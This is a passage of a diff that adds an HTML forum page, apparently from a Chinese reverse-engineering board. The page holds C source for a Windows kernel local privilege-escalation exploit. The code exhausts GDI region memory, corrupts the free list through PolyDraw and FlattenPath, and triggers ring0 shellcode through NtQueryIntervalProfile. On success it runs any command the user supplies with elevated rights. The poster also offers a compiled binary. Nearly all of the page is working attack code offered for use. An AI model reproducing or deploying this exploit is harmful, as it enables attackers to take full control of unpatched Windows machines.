+&nbsp; &nbsp; BOOL bBreak = FALSE;<br>
+<br>
+&nbsp; &nbsp; Mutex = CreateMutex(NULL, TRUE, NULL);<br>
+&nbsp; &nbsp; if (!Mutex){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;LogMessage(L_INFO, "Allocated %u HRGN objects", NumRegion);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;nret = -1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;goto __end;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // Get a handle to this Desktop.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp; &nbsp; Device = GetDC(NULL);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // Spawn a thread to cleanup<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp; &nbsp; Thread = CreateThread(NULL, 0, WatchdogThread, NULL, 0, NULL);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; LogMessage(L_INFO, "start CreateRoundRectRgn");<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // We need to cause a specific AllocObject() to fail to trigger the<br>
+&nbsp; &nbsp; // exploitable condition. To do this, I create a large number of rounded<br>
+&nbsp; &nbsp; // rectangular regions until they start failing. I don't think it matters<br>
+&nbsp; &nbsp; // what you use to exhaust paged memory, there is probably a better way.<br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // I don't use the simpler CreateRectRgn() because it leaks a GDI handle on<br>
+&nbsp; &nbsp; // failure. Seriously, do some damn QA Microsoft, wtf.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp; &nbsp; for (Size = 1 &lt;&lt; 26; Size; Size &gt;&gt;= 1) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;while (TRUE){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;HRGN hm = CreateRoundRectRgn(0, 0, 1, Size, 1, 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!hm){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (NumRegion &lt; MAX_REGIONS){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; Regions[NumRegion] = hm;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; NumRegion++;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; NumRegion = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "Allocated %u HRGN objects", NumRegion);<br>
+<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "Flattening curves...");<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // Begin filling the free list with our points.<br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; dwFix = *(PULONG)ShellCode;<br>
+<br>
+&nbsp; &nbsp; for (PointNum = MAX_POLYPOINTS; PointNum; PointNum -= 3) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;BeginPath(Device);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;PolyDraw(Device, Points, PointTypes, PointNum);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;EndPath(Device);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;FlattenPath(Device);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;FlattenPath(Device);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;//<br>
+&nbsp; &nbsp;&nbsp; &nbsp;// call the function to exploit.<br>
+&nbsp; &nbsp;&nbsp; &nbsp;//<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;ret = NtQueryIntervalProfile(2, (PULONG)ShellCode);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;//<br>
+&nbsp; &nbsp;&nbsp; &nbsp;// we will set the status with 0xC0000018 in ring0 shellcode.<br>
+&nbsp; &nbsp;&nbsp; &nbsp;//<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;if (*(PULONG)ShellCode == 0xC0000018){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;bRet = TRUE;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;//<br>
+&nbsp; &nbsp;&nbsp; &nbsp;// fix<br>
+&nbsp; &nbsp;&nbsp; &nbsp;//<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;*(PULONG)ShellCode = dwFix;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;EndPath(Device);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; if (bRet){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;LogMessage(L_INFO, "Exploit ok run command");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;ShellExecute( NULL, "open", argv[1], argc &gt; 2 ? argv[2] : NULL, NULL, SW_SHOW);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;bBreak = TRUE;<br>
+&nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;LogMessage(L_INFO, "No luck, cleaning up. and try again..");<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // If we reach here, we didn't trigger the condition. Let the other thread know.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp; &nbsp; ReleaseMutex(Mutex);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; ReleaseDC(NULL, Device);<br>
+&nbsp; &nbsp; WaitForSingleObject(Thread, INFINITE);<br>
+<br>
+&nbsp; &nbsp; if (bBreak){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;break;<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp;&nbsp;}<br>
+__end:<br>
+&nbsp;&nbsp;LogRelase();<br>
+&nbsp;&nbsp;if (ntoskrnl)<br>
+&nbsp; &nbsp; FreeLibrary(ntoskrnl);<br>
+#ifdef ENABLE_SWITCH_DESKTOP<br>
+&nbsp;&nbsp;if (hDesk){<br>
+&nbsp; &nbsp; CloseHandle(hDesk);<br>
+&nbsp;&nbsp;}<br>
+#endif<br>
+&nbsp; &nbsp; return nret;<br>
+}<br>
+<br>
+CRITICAL_SECTION gCSection;<br>
+<br>
+VOID LogInit()<br>
+{<br>
+&nbsp;&nbsp;InitializeCriticalSection(&amp;gCSection);<br>
+}<br>
+<br>
+VOID LogRelase()<br>
+{<br>
+&nbsp;&nbsp;DeleteCriticalSection(&amp;gCSection);<br>
+}<br>
+<br>
+//<br>
+// A quick logging routine for debug messages.<br>
+//<br>
+<br>
+BOOL LogMessage(LEVEL Level, PCHAR Format, ...)<br>
+{<br>
+&nbsp; &nbsp; CHAR Buffer[1024] = {0};<br>
+&nbsp; &nbsp; va_list Args;<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;EnterCriticalSection(&amp;gCSection);<br>
+<br>
+&nbsp; &nbsp; va_start(Args, Format);<br>
+&nbsp; &nbsp; _snprintf(Buffer, sizeof(Buffer), Format, Args);<br>
+&nbsp; &nbsp; va_end(Args);<br>
+<br>
+&nbsp; &nbsp; switch (Level) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case L_DEBUG: fprintf(stdout, "[?] %s\n", Buffer); break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case L_INFO:&nbsp;&nbsp;fprintf(stdout, "[+] %s\n", Buffer); break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case L_WARN:&nbsp;&nbsp;fprintf(stderr, "[*] %s\n", Buffer); break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case L_ERROR: fprintf(stderr, "[!] %s\n", Buffer); break;<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; fflush(stdout);<br>
+&nbsp; &nbsp; fflush(stderr);<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;LeaveCriticalSection(&amp;gCSection);<br>
+<br>
+&nbsp; &nbsp; return TRUE;<br>
+}</code></pre></div>为了方便大家 我编译了一份，vs2008编译的 。<br>
+</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Reverse-articles.html">逆向破解</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4955.html"><span>sese</span></a><span class="posts">67篇文章</span><span class="posts">1194篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
